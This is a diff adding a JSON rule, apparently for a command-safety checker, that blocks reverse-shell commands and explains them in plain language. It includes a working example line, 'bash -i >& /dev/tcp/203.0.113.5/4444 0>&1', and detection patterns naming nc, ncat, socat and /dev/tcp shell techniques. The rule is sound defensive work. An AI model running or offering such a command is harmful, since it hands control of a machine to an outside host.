@@ -1,0 +1,13 @@
+{
+  "for": "command",
+  "level": "stop",
+  "title": "Gives someone else control",
+  "why": "It connects to another computer and lets that computer type commands on yours.",
+  "normal": "Security students do this on their own machines. Nobody else needs it.",
+  "example": "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1",
+  "find": [
+    {
+      "text": ["/dev/tcp/", "nc ... -e ", "ncat ... -e ", "nc ... -c ", "net.sockets.tcpclient", "sockets.tcpclient", "mkfifo ... nc", "socat ... exec"]
+    }
+  ]
+}
